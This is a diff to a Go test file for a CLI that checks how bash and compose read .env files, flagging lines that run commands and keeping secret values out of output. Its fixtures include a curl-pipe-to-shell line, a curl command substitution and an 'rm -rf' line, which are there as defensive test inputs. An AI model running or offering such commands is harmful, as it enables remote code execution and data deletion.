@@ -37,6 +37,10 @@ func write(t *testing.T, name, content string) string {
 	return p
 }
 
+// TestGolden is a docs-drift check, not a model test: it pins the output
+// format (layout, wording, JSON field order) on the toy readers, so a change
+// to the format shows up as a diff in testdata/*.txt. The real-model checks of
+// what check reports are TestCheckRealModels and TestRealModelsNoValueBytes.
 func TestGolden(t *testing.T) {
 	newFPKey = func() []byte { return []byte("fixed key for the golden test") }
 	defer func() { newFPKey = report.NewFPKey }()
@@ -232,5 +236,83 @@ func TestNonRegularFiles(t *testing.T) {
 		if _, _, code := runCLI("check", noread); code != exitInput {
 			t.Errorf("mode 000: exit %d, want %d", code, exitInput)
 		}
+	}
+}
+
+// TestCheckRealModels: the exit rule with the real models. Agreement is not
+// enough: a reader that runs a command, refuses the file in some environment
+// or cannot be followed (its model abstains) makes check exit 1.
+func TestCheckRealModels(t *testing.T) {
+	realModels(t)
+	for _, c := range []struct {
+		name, src, readers string
+		want               int
+		file               []string // each must appear in the text output
+	}{
+		{"command substitution", "X=$(curl https://example.invalid/x)\n", "bash", exitDiffer,
+			[]string{"file: matches\n  runs a command  bash\n", "X: matches\n  runs a command  bash\n"}},
+		{"pipe alone on its line", "curl -s https://example.invalid/x | sh\n", "bash", exitDiffer,
+			[]string{"file: unknown\n  unknown  bash\n"}},
+		{"pipe after a key", "A=1\ncurl -s https://example.invalid/x | sh\n", "bash", exitDiffer,
+			[]string{"file: unknown\n  unknown  bash\n", "A: unknown\n  unknown  bash\n"}},
+		{"subshell", "(id)\n", "bash", exitDiffer, []string{"file: unknown\n"}},
+		{"redirection", "id > /w/x\n", "bash", exitDiffer, []string{"file: unknown\n"}},
+		{"command after a lost line", "A=1 && true\nrm -rf /tmp/x\n", "bash", exitDiffer, []string{"file: unknown\n"}},
+		{"required variable", "X=${C:?boom}\n", "compose", exitDiffer,
+			[]string{"file: matches\n  refused in some environments  compose\n", "X: matches\n  depends on the environment  compose\n"}},
+		{"environment value", "X=$HOME\n", "compose", exitDiffer, []string{"depends on the environment  compose"}},
+		{"plain value", "A=1\n", "bash", exitAgree, []string{"file: matches\n  reads it  bash\n"}},
+		{"plain value, every reader", "A=1\nB=two\n", "", exitAgree, []string{"2 keys: 2 match, 0 differ, 0 unknown"}},
+	} {
+		args := []string{"check", write(t, "case.env", c.src)}
+		if c.readers != "" {
+			args = append(args, "--readers", c.readers)
+		}
+		out, errOut, code := runCLI(args...)
+		if code != c.want {
+			t.Errorf("%s: exit %d, want %d; stderr %q\n%s", c.name, code, c.want, errOut, out)
+		}
+		for _, f := range c.file {
+			if !strings.Contains(out, f) {
+				t.Errorf("%s: output lacks %q:\n%s", c.name, f, out)
+			}
+		}
+	}
+	if _, errOut, _ := runCLI("check", "--help"); !strings.Contains(errOut, "exit 0 only when") {
+		t.Errorf("check --help does not state the exit rule:\n%s", errOut)
+	}
+}
+
+// TestRealModelsNoValueBytes is TestNoValueBytesWithoutShowValues with the
+// seven real models: no value, and no part a reader cuts out of one, appears
+// in text or JSON output without --show-values.
+func TestRealModelsNoValueBytes(t *testing.T) {
+	realModels(t)
+	newFPKey = report.NewFPKey // random per run, as in production
+	secrets := []string{"hunter2-Zq8wX", "s3cr3t#tail-Kp", "\x1b]0;pwn\x07-Vm", "caf\xc3\xa9-\xff-Rt", "QuOtEd-Jj", "multi\\nline-Wd"}
+	var file strings.Builder
+	for i, s := range secrets {
+		file.WriteString("K" + string(rune('A'+i)) + "=" + s + "\n")
+	}
+	file.WriteString("Q=\"" + secrets[4] + "\"\nS='" + secrets[0] + "'\nH=" + secrets[1][:6] + " #" + secrets[1][7:] + "\n")
+	p := write(t, "secrets.env", file.String())
+	for _, args := range [][]string{{"check", p}, {"check", "--json", p}} {
+		out, _, code := runCLI(args...)
+		if code != exitDiffer && code != exitAgree {
+			t.Fatalf("%v: exit %d", args, code)
+		}
+		if !strings.Contains(out, "fp") {
+			t.Fatalf("%v: no fingerprint in output:\n%s", args, out)
+		}
+		for _, s := range secrets {
+			for _, form := range append(leaks(s), "s3cr3t", "tail-Kp", "QuOtEd", "hunter2", "pwn", "Wd") {
+				if strings.Contains(out, form) {
+					t.Errorf("%v: output holds value form %q:\n%s", args, form, out)
+				}
+			}
+		}
+	}
+	if out, _, _ := runCLI("check", "--show-values", p); !strings.Contains(out, "hunter2-Zq8wX") {
+		t.Errorf("--show-values does not print the values:\n%s", out)
 	}
 }
